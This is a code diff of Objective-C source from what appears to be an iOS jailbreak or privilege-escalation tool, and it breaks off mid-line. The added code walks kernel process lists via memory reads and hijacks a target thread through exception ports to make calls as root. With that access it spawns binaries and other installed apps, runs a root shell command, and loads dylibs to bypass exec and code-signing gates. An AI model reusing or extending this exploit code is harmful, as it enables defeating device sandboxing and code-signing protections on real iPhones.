@@ -16,6 +16,7 @@
 #import <signal.h>
 #import <sys/proc.h>
 #import <sys/sysctl.h>
+#import <sys/stat.h>
 #import <sys/ucontext.h>
 #import <unistd.h>
 
@@ -684,6 +685,21 @@ static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
     uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
     uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
     if (!RCIsKernelPointer(table) || index + 5 > mask) {
+        // Fallback: walk allproc list by pid instead of failing on unsafe bucket.
+        uint64_t allprocHead = 0;
+        if (RCRead64(o->allproc + slide, &allprocHead, NULL, @"allproc head")) {
+            uint64_t p = RCPointerForAccess(allprocHead);
+            for (int i = 0; p && i < 4096 && RCIsKernelPointer(p); ++i) {
+                uint32_t pPid = UINT32_MAX;
+                if (RCRead32(p + o->proc_pid, &pPid, NULL, @"proc.p_pid") && pPid == (uint32_t)wanted) {
+                    *procOut = p;
+                    return YES;
+                }
+                uint64_t nextRaw = 0;
+                if (!RCRead64(p + o->proc_list_next, &nextRaw, NULL, @"proc.p_next")) break;
+                p = RCPointerForAccess(nextRaw);
+            }
+        }
         if (error) *error = RCError(23, @"unsafe PID hash bucket");
         return NO;
     }
@@ -9385,33 +9401,307 @@ static BOOL RCDuoRunRootOps(
         NSUInteger pi = [argsArr indexOfObject:@"--rc-spawn-path"];
         if (pi != NSNotFound && pi + 1 < argsArr.count) targetBin = argsArr[pi + 1];
 
-        uint8_t b[80];
-        memset(b, 0, sizeof b);
-        strncpy((char *)b, targetBin.fileSystemRepresentation, 0x17);
-        strncpy((char *)(b + 0x18), tag.UTF8String, 7);
-        uint64_t *qp = (uint64_t *)(b + 0x20);
-        qp[0] = cbuf;          // argv[0]
-        qp[1] = cbuf + 0x18;   // argv[1] = tag
-        qp[2] = 0;             // argv[2] = NULL; b+0x38 doubles as envp[0]=NULL
+        // Compact multi-control batch on fresh buffer (avoid 0x17 truncation bug).
+        arguments[0] = 0x4000;
+        RC_ROOT_CALL(mallocFn, 1, @"compact:malloc4k");
+        uint64_t cb = result;
+        uint8_t bb[0x600];
+        memset(bb, 0, sizeof bb);
+        NSString *bp = NSBundle.mainBundle.bundlePath;
+        NSString *pTid = [bp stringByAppendingPathComponent:@"t_id"];
+        NSString *pDemo = NSBundle.mainBundle.executablePath;
+        strncpy((char *)bb + 0x000, pTid.fileSystemRepresentation, 0xff);
+        strncpy((char *)bb + 0x100, pDemo.fileSystemRepresentation, 0xff);
+        strcpy((char *)bb + 0x200, "/sbin/mount");
+        strcpy((char *)bb + 0x220, "process-exec");
+        strcpy((char *)bb + 0x240, "id");
+        uint64_t avTid[3] = {cb+0x000, cb+0x240, 0};
+        uint64_t avDemo[3] = {cb+0x100, cb+0x240, 0};
+        uint64_t avMnt[3] = {cb+0x200, cb+0x240, 0};
+        memcpy(bb + 0x260, avTid, sizeof avTid);
+        memcpy(bb + 0x278, avDemo, sizeof avDemo);
+        memcpy(bb + 0x290, avMnt, sizeof avMnt);
         if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
-                exceptionPort, pending, pendingActive, cbuf, b, sizeof b,
+                exceptionPort, pending, pendingActive, cb, bb, sizeof bb,
                 setjmpFn, logger, error)) return NO;
 
-        arguments[0] = cbuf + 0x40; // pidSlot at 0x40, envp at 0x38 (NULL)
-        arguments[1] = cbuf;
-        arguments[2] = 0;
-        arguments[3] = 0;
-        arguments[4] = cbuf + 0x20;
-        arguments[5] = cbuf + 0x38;
-        arguments[6] = arguments[7] = 0;
-        RC_ROOT_CALL(spawnF, 6, @"compact:posix_spawn");
-        long long rc = (long long)result;
+        uint64_t spawnP = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+        uint64_t spawnAttrInit = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawnattr_init");
+        uint64_t spawnAttrSetFlags = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawnattr_setflags");
+        uint64_t sbCheck = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_check");
+        uint64_t csopsFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "csops");
+        uint64_t getpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
 
-        arguments[0] = 500000;
-        arguments[1] = arguments[2] = arguments[3] = 0;
-        RC_ROOT_CALL(usleepF, 1, @"compact:usleep");
-        RCLog(logger, @"RC DUO COMPACT posix_spawn(%s) rc=%lld",
-              targetBin.UTF8String, rc);
+        arguments[0]=getpidFn?0:0; arguments[1]=arguments[2]=arguments[3]=0;
+        RC_ROOT_CALL(getpidFn, 0, @"compact:getpid");
+        uint64_t targetPid = result;
+
+        if (csopsFn) {
+            uint32_t csbuf = 0; // read via local pointer in target? use malloc'd scratch cb+0x500
+            (void)csbuf;
+            arguments[0]=targetPid; arguments[1]=0; arguments[2]=cb+0x500; arguments[3]=4;
+            RC_ROOT_CALL(csopsFn, 4, @"compact:csops");
+            RCLog(logger, @"RC DUO COMPACT2 csops_status rc=%lld", (long long)result);
+        }
+
+        // 1) spawn Demo main binary
+        arguments[0]=cb+0x300; arguments[1]=cb+0x100; arguments[2]=0; arguments[3]=0;
+        arguments[4]=cb+0x278; arguments[5]=0; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnP, 6, @"compact:spawn_demo");
+        long long rcDemo = (long long)result;
+
+        // 2-pre) Route A: spawn /private/var/jb/jbtool (Development-signed, sibling dev profile)
+        {
+            uint8_t jpb[0x120]; memset(jpb, 0, sizeof jpb);
+            strcpy((char *)jpb, "/private/var/jb/jbtool");
+            strcpy((char *)jpb + 0x100, "devok");
+            uint64_t avJ[3] = {cb+0xe00, cb+0xf00, 0};
+            memcpy(jpb + 0x40, avJ, sizeof avJ);
+            // Fix string placement: path at cb+0xe00, tag at cb+0xf00 (avoid overlap with av array)
+            uint8_t smallb[0x40]; memset(smallb, 0, sizeof smallb);
+            strcpy((char *)smallb, "/private/var/jb/jbtool");
+            RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0xe00, smallb, 0x40, setjmpFn, logger, error);
+            memset(smallb, 0, sizeof smallb); strcpy((char *)smallb, "devok");
+            RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0xf00, smallb, 0x40, setjmpFn, logger, error);
+            uint8_t avbuf[32]; memcpy(avbuf, avJ, sizeof avJ);
+            RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0xf40, avbuf, 32, setjmpFn, logger, error);
+            arguments[0]=cb+0x300; arguments[1]=cb+0xe00; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0xf40; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, @"compact:spawn_jbtool_dev");
+            long long rcJbDev = (long long)result;
+            uint32_t jpid=0; RCRead(cb+0x300, &jpid, 4, NULL, @"jpid");
+            // stat helper and profile from inside dtdeviceinfod too
+            uint64_t statFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "stat");
+            long long stJb=-9, stPr=-9; uint32_t mJb=0, mPr=0;
+            if (statFn) {
+                arguments[0]=cb+0xe00; arguments[1]=cb+0x1200; arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(statFn, 2, @"stat:jb_tool"); stJb = (long long)result;
+                // st_mode at +4 on Darwin arm64
+                uint16_t mode16=0; RCRead(cb+0x1204, &mode16, 2, NULL, @"mode16"); mJb = mode16 & 07777;
+                arguments[0]=cb+0x1240; arguments[1]=cb+0x1280; arguments[2]=arguments[3]=0;
+                uint8_t prpb[0x40]; memset(prpb,0,sizeof prpb);
+                strcpy((char *)prpb, "/private/var/jb/embedded.mobileprovision");
+                RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                        exceptionPort, pending, pendingActive, cb+0x1240, prpb, 0x40, setjmpFn, logger, error);
+                arguments[0]=cb+0x1240; arguments[1]=cb+0x1280; arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(statFn, 2, @"stat:jb_prof"); stPr = (long long)result;
+                RCRead(cb+0x1284, &mode16, 2, NULL, @"mode16p"); mPr = mode16 & 07777;
+            }
+            RCLog(logger, @"RC DUO ROUTE A JBDEV spawnRc=%lld pid=%u statJb=%lld mode=%#o statProf=%lld profMode=%#o",
+                  rcJbDev, jpid, stJb, mJb, stPr, mPr);
+        }
+
+        // 2) spawn t_id attr=NULL
+        arguments[0]=cb+0x300; arguments[1]=cb+0x000; arguments[2]=0; arguments[3]=0;
+        arguments[4]=cb+0x260; arguments[5]=0; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnP, 6, @"compact:spawn_tid_nullattr");
+        long long rcTidNull = (long long)result;
+
+        // 3) spawn t_id with explicit attr flags=0
+        if (spawnAttrInit && spawnAttrSetFlags) {
+            arguments[0]=cb+0x400; RC_ROOT_CALL(spawnAttrInit, 1, @"attr_init");
+            arguments[0]=cb+0x400; arguments[1]=0; RC_ROOT_CALL(spawnAttrSetFlags, 2, @"attr_setflags0");
+            arguments[0]=cb+0x300; arguments[1]=cb+0x000; arguments[2]=cb+0x400; arguments[3]=0;
+            arguments[4]=cb+0x260; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, @"compact:spawn_tid_explicitattr");
+        }
+        long long rcTidAttr = (long long)result;
+
+        // 4) control /sbin/mount attr=NULL (no stdout redirect)
+        arguments[0]=cb+0x300; arguments[1]=cb+0x200; arguments[2]=0; arguments[3]=0;
+        arguments[4]=cb+0x290; arguments[5]=0; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnP, 6, @"compact:spawn_mount");
+        long long rcMnt2 = (long long)result;
+
+        RCLog(logger, @"RC DUO COMPACT2 SPAWN demo=%lld t_id_null=%lld t_id_attr=%lld mount=%lld",
+              rcDemo, rcTidNull, rcTidAttr, rcMnt2);
+
+        // Test Sub.app/SubBin (nested app bundle with Info.plist bound, executable replaced by t_prof_id)
+        {
+            NSString *pSub = [bp stringByAppendingPathComponent:@"Sub.app/SubBin"];
+            uint8_t sb8[0x120];
+            memset(sb8, 0, sizeof sb8);
+            strncpy((char *)sb8, pSub.fileSystemRepresentation, 0xff);
+            uint64_t avS[3] = {cb+0xa00, 0, 0};
+            memcpy(sb8 + 0x100, avS, sizeof avS);
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0xa00, sb8, sizeof sb8,
+                    setjmpFn, logger, error)) return NO;
+            arguments[0]=cb+0x300; arguments[1]=cb+0xa00; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0xb00; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, @"compact:spawn_subapp");
+            long long rcSub = (long long)result;
+            uint32_t subPid = 0;
+            RCRead(cb+0x300, &subPid, 4, NULL, @"subpid");
+            // kill(pid, 0) to check alive
+            uint64_t killFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "kill");
+            long long aliveDemo=-9, aliveSub=-9;
+            if (killFn) {
+                uint32_t dpid=0; RCRead(cb+0x300, &dpid, 4, NULL, @"dpid");
+                (void)dpid;
+                arguments[0]=subPid; arguments[1]=0; arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(killFn, 2, @"kill:sub0");
+                aliveSub = (long long)result;
+            }
+            RCLog(logger, @"RC DUO SUBAPP SPAWN rc=%lld subPid=%u kill0=%lld", rcSub, subPid, aliveSub);
+        }
+
+        // TEST t_copy (byte-identical copy of Demo main binary, cdhash already trusted)
+        // and mount_in_bundle (Apple-signed mount placed inside app bundle)
+        {
+            NSString *pTc = [bp stringByAppendingPathComponent:@"t_copy"];
+            NSString *pMb = [bp stringByAppendingPathComponent:@"mount_in_bundle"];
+            uint8_t tb[0x200];
+            memset(tb, 0, sizeof tb);
+            strncpy((char *)tb, pTc.fileSystemRepresentation, 0x180);
+            strncpy((char *)tb + 0x190, pMb.fileSystemRepresentation, 0x70);
+            // write paths into cb+0xc00 via remote buffer
+            uint8_t big[0x220]; memset(big, 0, sizeof big);
+            strncpy((char *)big, pTc.fileSystemRepresentation, 0xff);
+            strncpy((char *)big + 0x100, pMb.fileSystemRepresentation, 0xff);
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0xc00, big, sizeof big,
+                    setjmpFn, logger, error)) return NO;
+            uint64_t killFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "kill");
+            arguments[0]=cb+0x300; arguments[1]=cb+0xc00; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0x278; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, @"compact:spawn_tcopy");
+            long long rcTc = (long long)result;
+            uint32_t tcPid = 0; RCRead(cb+0x300, &tcPid, 4, NULL, @"tcpid");
+            long long tcAlive = -99;
+            if (tcPid && killFn) {
+                arguments[0]=tcPid; arguments[1]=0; arguments[2]=arguments[3]=0;
+                RC_ROOT_CALL(killFn, 2, @"kill:tc0");
+                tcAlive = (long long)result;
+            }
+            arguments[0]=cb+0x300; arguments[1]=cb+0xd00; arguments[2]=0; arguments[3]=0;
+            arguments[4]=cb+0x290; arguments[5]=0; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnP, 6, @"compact:spawn_mountbundle");
+            long long rcMb = (long long)result;
+            RCLog(logger, @"RC DUO TCOPY SPAWN t_copy=%lld tcPid=%u tcAlive=%lld mount_in_bundle=%lld",
+                  rcTc, tcPid, tcAlive, rcMb);
+
+            // Spawn other installed apps' main executables (LaunchServices-registered paths)
+            const char *otherPaths[3] = {
+                "/private/var/containers/Bundle/Application/52D64ECB-A29F-49F2-A4E5-10CD47A9E286/NSKSign.app/NSKSign",
+                "/private/var/containers/Bundle/Application/A2D57DD8-CD51-47B7-9621-CE5085415021/Erosion.app/Erosion",
+                "/private/var/containers/Bundle/Application/235E6BE9-269E-4B38-8CD4-EF2F2FB9B470/Runner.app/Runner"
+            };
+            long long rcOthers[3] = {-99,-99,-99};
+            for (int k=0;k<3;k++) {
+                uint8_t opb[0x120]; memset(opb, 0, sizeof opb);
+                strncpy((char *)opb, otherPaths[k], 0xff);
+                if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                        exceptionPort, pending, pendingActive, cb+0x1000, opb, 0x120,
+                        setjmpFn, logger, error)) return NO;
+                uint64_t avO[2] = {cb+0x1000, 0};
+                memcpy(opb, avO, sizeof avO);
+                // write argv separately to cb+0x1180
+                uint8_t avb[16]; memcpy(avb, avO, 16);
+                RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                        exceptionPort, pending, pendingActive, cb+0x1180, avb, 16, setjmpFn, logger, error);
+                arguments[0]=cb+0x300; arguments[1]=cb+0x1000; arguments[2]=0; arguments[3]=0;
+                arguments[4]=cb+0x1180; arguments[5]=0; arguments[6]=arguments[7]=0;
+                RC_ROOT_CALL(spawnP, 6, @"compact:spawn_otherapp");
+                rcOthers[k] = (long long)result;
+                uint32_t opid=0; RCRead(cb+0x300, &opid, 4, NULL, @"opid");
+                if (rcOthers[k]==0 && opid && killFn) {
+                    arguments[0]=opid; arguments[1]=9; arguments[2]=arguments[3]=0;
+                    RC_ROOT_CALL(killFn, 2, @"kill:otherapp");
+                }
+            }
+            RCLog(logger, @"RC DUO OTHERAPPS SPAWN nsk=%lld ero=%lld pil=%lld", rcOthers[0], rcOthers[1], rcOthers[2]);
+
+            // Spawn trusted Demo main binary in --jb-child mode to run a real shell command as root
+            {
+                const char *shcmd = "id; uname -a; ls -ld /private/var/jb; ls /sbin /usr/sbin /bin | head -60 > /private/var/mobile/.jb_ls.txt; touch /private/var/jb/.from_root_child";
+                uint8_t childBuf[0x800]; memset(childBuf, 0, sizeof childBuf);
+                strncpy((char *)childBuf, NSBundle.mainBundle.executablePath.fileSystemRepresentation, 0x1ff);
+                strcpy((char *)childBuf + 0x200, "--jb-child");
+                strcpy((char *)childBuf + 0x220, "sh");
+                strncpy((char *)childBuf + 0x240, shcmd, 0x3ff);
+                uint64_t avC[5] = {cb+0x1400, cb+0x1600, cb+0x1620, cb+0x1640, 0};
+                memcpy(childBuf + 0x600, avC, sizeof avC);
+                if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                        exceptionPort, pending, pendingActive, cb+0x1400, childBuf, sizeof childBuf,
+                        setjmpFn, logger, error)) return NO;
+                arguments[0]=cb+0x300; arguments[1]=cb+0x1400; arguments[2]=0; arguments[3]=0;
+                arguments[4]=cb+0x1a00; arguments[5]=0; arguments[6]=arguments[7]=0;
+                RC_ROOT_CALL(spawnP, 6, @"compact:spawn_jbchild");
+                long long rcChild = (long long)result;
+                uint32_t cpid=0; RCRead(cb+0x300, &cpid, 4, NULL, @"cpid");
+                RCLog(logger, @"RC DUO JBCHILD SPAWN rc=%lld pid=%u", rcChild, cpid);
+            }
+        }
+
+        if (sbCheck) {
+            // sandbox_check(pid, op, SANDBOX_CHECK_CANONICAL(1)|NO_REPORT(0x40000000), path)
+            arguments[0]=targetPid; arguments[1]=cb+0x220;
+            arguments[2]=0x40000001u; arguments[3]=cb+0x000; arguments[4]=arguments[5]=0;
+            RC_ROOT_CALL(sbCheck, 4, @"sbc:tid_proc_exec");
+            long long seTid = (long long)result;
+            arguments[0]=targetPid; arguments[1]=cb+0x220;
+            arguments[2]=0x40000001u; arguments[3]=cb+0x200; arguments[4]=arguments[5]=0;
+            RC_ROOT_CALL(sbCheck, 4, @"sbc:mount_proc_exec");
+            long long seMnt = (long long)result;
+            RCLog(logger, @"RC DUO COMPACT2 SBC process-exec tid=%lld mount=%lld", seTid, seMnt);
+        }
+
+        // Direct in-process dylib loading (bypasses posix_spawn exec gate entirely).
+        {
+            uint64_t dlopenFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "dlopen");
+            uint64_t dlerrorFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "dlerror");
+            NSString *bpDy = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"libjbtool.dylib"];
+            uint8_t dbuf[0x200];
+            memset(dbuf, 0, sizeof dbuf);
+            strcpy((char *)dbuf, "/private/var/jb/libjbtool.dylib");
+            strncpy((char *)dbuf + 0x100, bpDy.fileSystemRepresentation, 0xff);
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0x700, dbuf, sizeof dbuf,
+                    setjmpFn, logger, error)) return NO;
+            long long h1=-1, h2=-1, e1=0, e2=0;
+            // RTLD_NOW=2 | RTLD_LOCAL=0x4 (use 2)
+            arguments[0]=cb+0x700; arguments[1]=2; arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(dlopenFn, 2, @"dlopen:jbdir_dylib");
+            h1=(long long)result;
+            arguments[0]=cb+0x800; arguments[1]=2; arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(dlopenFn, 2, @"dlopen:bundle_dylib");
+            h2=(long long)result;
+            RCLog(logger, @"RC DUO DLOPEN jbDirHandle=0x%llx bundleHandle=0x%llx (0=fail)", h1, h2);
+            // Control dlopen: libSystem.B.dylib (already loaded, must succeed if dlopen works)
+            strcpy((char *)dbuf, "/usr/lib/libSystem.B.dylib");
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, cb+0x900, dbuf, 0x40,
+                    setjmpFn, logger, error)) return NO;
+            arguments[0]=cb+0x900; arguments[1]=2; arguments[2]=arguments[3]=0;
+            RC_ROOT_CALL(dlopenFn, 2, @"dlopen:libsystem");
+            long long hLib = (long long)result;
+            if (dlerrorFn && (h1==0 || h2==0)) {
+                arguments[0]=arguments[1]=arguments[2]=0;
+                RC_ROOT_CALL(dlerrorFn, 0, @"dlerror");
+                char errbuf[512]={0};
+                if (result && RCRead((uint64_t)result, errbuf, 511, NULL, @"dlerrstr")) {
+                    RCLog(logger, @"RC DUO DLOPEN dlerror='%s'", errbuf);
+                }
+            }
+            // Also read csops flags (cb+0x500)
+            uint32_t csflags=0;
+            RCRead(cb+0x500, &csflags, 4, NULL, @"csflags");
+            RCLog(logger, @"RC DUO DLOPEN hLibSystem=0x%llx targetCsFlags=0x%x", hLib, csflags);
+            // Check marker file existence from local app right away
+            struct stat mst;
+            int mr = stat("/private/var/mobile/.jbtool_dylib", &mst);
+            char mtxt[256]={0};
+            if (mr==0) {
+                int mfd=open("/private/var/mobile/.jbtool_dylib", O_RDONLY);
+                if (mfd>=0) { (void)!read(mfd, mtxt, 255); close(mfd); }
+            }
+            RCLog(logger, @"RC DUO DLOPEN MARKER statRc=%d content='%s'", mr, mtxt);
+        }
+        (void)targetBin;
         return YES;
     }
 
@@ -9625,6 +9915,155 @@ static BOOL RCDuoRunRootOps(
         if (usleepFn) {
             arguments[0]=800000; arguments[1]=arguments[2]=arguments[3]=0;
             RC_ROOT_CALL(usleepFn, 1, @"usleep");
+        }
+    }
+    // Extra profile-signed standalone binary variants with sibling embedded.mobileprovision.
+    {
+        uint64_t sb2 = buffer + 0x1000;
+        uint8_t st2[0x240];
+        memset(st2, 0, sizeof st2);
+        strcpy((char *)st2 + 0x00, "/private/var/jb/t_id");
+        strcpy((char *)st2 + 0x20, "/private/var/jb/t_full");
+        strcpy((char *)st2 + 0x40, "/private/var/jb/t_gta");
+        strcpy((char *)st2 + 0x60, "id1");
+        strcpy((char *)st2 + 0x68, "full1");
+        strcpy((char *)st2 + 0x70, "gta1");
+        uint64_t av1[3] = {sb2+0x00, sb2+0x60, 0};
+        uint64_t av2[3] = {sb2+0x20, sb2+0x68, 0};
+        uint64_t av3[3] = {sb2+0x40, sb2+0x70, 0};
+        uint64_t ep[2]  = {sb2+0x80, 0};
+        strcpy((char *)st2 + 0x80, "PATH=/usr/sbin:/usr/bin:/sbin:/bin");
+        memcpy(st2 + 0xa0, av1, sizeof av1);
+        memcpy(st2 + 0xb8, av2, sizeof av2);
+        memcpy(st2 + 0xd0, av3, sizeof av3);
+        memcpy(st2 + 0xe8, ep, sizeof ep);
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, sb2, st2, sizeof st2,
+                setjmpFn, logger, error)) return NO;
+        // Bundle-path variants (Sandbox allows spawning from app bundle path).
+        NSString *bp = NSBundle.mainBundle.bundlePath;
+        NSString *bi1 = [bp stringByAppendingPathComponent:@"t_id"];
+        NSString *bi2 = [bp stringByAppendingPathComponent:@"t_full"];
+        NSString *bi3 = [bp stringByAppendingPathComponent:@"t_gta"];
+        uint8_t bst[0x200];
+        memset(bst, 0, sizeof bst);
+        strncpy((char *)bst+0x00, bi1.fileSystemRepresentation, 0x7f);
+        strncpy((char *)bst+0x80, bi2.fileSystemRepresentation, 0x7f);
+        uint64_t bav1[3] = {0, sb2+0x60, 0}; (void)bav1;
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, sb2+0x100, bst, 0x100,
+                setjmpFn, logger, error)) return NO;
+        uint64_t bav[3] = {sb2+0x100, sb2+0x60, 0};
+        uint64_t bav2[3] = {sb2+0x180, sb2+0x60, 0};
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, sb2+0x200, bav, sizeof bav,
+                setjmpFn, logger, error)) return NO;
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, sb2+0x218, bav2, sizeof bav2,
+                setjmpFn, logger, error)) return NO;
+        long long b1=-1, b2=-1;
+        arguments[0]=pidAddr; arguments[1]=sb2+0x100; arguments[2]=0; arguments[3]=0;
+        arguments[4]=sb2+0x200; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnFn, 6, @"spawn:bundle_t_id");
+        b1=(long long)result;
+        if (usleepFn) { arguments[0]=500000; arguments[1]=arguments[2]=arguments[3]=0; RC_ROOT_CALL(usleepFn,1,@"ub1"); }
+        arguments[0]=pidAddr; arguments[1]=sb2+0x180; arguments[2]=0; arguments[3]=0;
+        arguments[4]=sb2+0x218; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnFn, 6, @"spawn:bundle_t_full");
+        b2=(long long)result;
+        if (usleepFn) { arguments[0]=500000; arguments[1]=arguments[2]=arguments[3]=0; RC_ROOT_CALL(usleepFn,1,@"ub2"); }
+        RCLog(logger, @"RC DUO BUNDLE SPAWN rcBid=%lld rcBFull=%lld", b1, b2);
+
+        long long r1=-1, r2=-1, r3=-1;
+        arguments[0]=pidAddr; arguments[1]=sb2+0x00; arguments[2]=0; arguments[3]=0;
+        arguments[4]=sb2+0xa0; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnFn, 6, @"spawn:t_id");
+        r1=(long long)result;
+        if (usleepFn) { arguments[0]=400000; arguments[1]=arguments[2]=arguments[3]=0; RC_ROOT_CALL(usleepFn,1,@"usp1"); }
+
+        arguments[0]=pidAddr; arguments[1]=sb2+0x20; arguments[2]=0; arguments[3]=0;
+        arguments[4]=sb2+0xb8; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnFn, 6, @"spawn:t_full");
+        r2=(long long)result;
+        if (usleepFn) { arguments[0]=400000; arguments[1]=arguments[2]=arguments[3]=0; RC_ROOT_CALL(usleepFn,1,@"usp2"); }
+
+        arguments[0]=pidAddr; arguments[1]=sb2+0x40; arguments[2]=0; arguments[3]=0;
+        arguments[4]=sb2+0xd0; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+        RC_ROOT_CALL(spawnFn, 6, @"spawn:t_gta");
+        r3=(long long)result;
+        if (usleepFn) { arguments[0]=600000; arguments[1]=arguments[2]=arguments[3]=0; RC_ROOT_CALL(usleepFn,1,@"usp3"); }
+        RCLog(logger, @"RC DUO PROFILE SPAWN rcId=%lld rcFull=%lld rcGta=%lld", r1, r2, r3);
+
+        // Decisive control matrix: platform binary copied to non-system paths.
+        // Separates directory-MAC policy from code-signing/trust policy.
+        {
+            NSString *mCopyJb = @"/private/var/jb/mount_copy";
+            NSString *mCopyBp = [NSBundle.mainBundle.bundlePath stringByAppendingPathComponent:@"mount_copy"];
+            NSFileManager *fm = NSFileManager.defaultManager;
+            [fm removeItemAtPath:mCopyJb error:nil];
+            [fm removeItemAtPath:mCopyBp error:nil];
+            NSData *mb = [NSData dataWithContentsOfFile:@"/sbin/mount"];
+            BOOL c1 = [mb writeToFile:mCopyJb atomically:YES];
+            BOOL c2 = [mb writeToFile:mCopyBp atomically:YES];
+            chmod(mCopyJb.fileSystemRepresentation, 0755);
+            chmod(mCopyBp.fileSystemRepresentation, 0755);
+            uint8_t mst[0x300];
+            memset(mst, 0, sizeof mst);
+            strncpy((char *)mst + 0x000, mCopyJb.fileSystemRepresentation, 0xff);
+            strncpy((char *)mst + 0x100, mCopyBp.fileSystemRepresentation, 0xff);
+            uint64_t mav1[3] = {sb2 + 0x400, sb2 + 0x600, 0};
+            uint64_t mav2[3] = {sb2 + 0x500, sb2 + 0x600, 0};
+            strcpy((char *)mst + 0x200, "mount");
+            memcpy(mst + 0x208, mav1, sizeof mav1);
+            memcpy(mst + 0x220, mav2, sizeof mav2);
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, sb2+0x400, mst+0x000, 0x100,
+                    setjmpFn, logger, error)) return NO;
+            if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, sb2+0x500, mst+0x100, 0x130,
+                    setjmpFn, logger, error)) return NO;
+            long long mc1=-1, mc2=-1;
+            arguments[0]=pidAddr; arguments[1]=sb2+0x400; arguments[2]=0; arguments[3]=0;
+            arguments[4]=sb2+0x608; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnFn, 6, @"spawn:mount_jb");
+            mc1=(long long)result;
+            arguments[0]=pidAddr; arguments[1]=sb2+0x500; arguments[2]=0; arguments[3]=0;
+            arguments[4]=sb2+0x620; arguments[5]=sb2+0xe8; arguments[6]=arguments[7]=0;
+            RC_ROOT_CALL(spawnFn, 6, @"spawn:mount_bp");
+            mc2=(long long)result;
+            RCLog(logger, @"RC DUO CONTROL MATRIX wrote=%d/%d mountCopyJb=%lld mountCopyBp=%lld", c1, c2, mc1, mc2);
+
+            // Filesystem / MAC label permission checks in the target root context:
+            // Is EACCES(13) coming from POSIX directory/file mode (vnode_authorize) or MACF exec?
+            void *hSys = dlopen("/usr/lib/libSystem.B.dylib", RTLD_NOW);
+            long (*fnAccess)(const char *, int) = (long (*)(const char *, int))dlsym(hSys, "access");
+            int (*fnOpen)(const char *, int, ...) = (int (*)(const char *, int, ...))dlsym(hSys, "open");
+            long (*fnClose)(int) = (long (*)(int))dlsym(hSys, "close");
+            int (*fnSandboxCheck)(const char *, const char *, uint32_t, ...) = (int (*)(const char *, const char *, uint32_t, ...))dlsym(hSys, "sandbox_check");
+            if (fnAccess && fnOpen) {
+                long aMountJb = fnAccess(mCopyJb.fileSystemRepresentation, 1); // X_OK=1
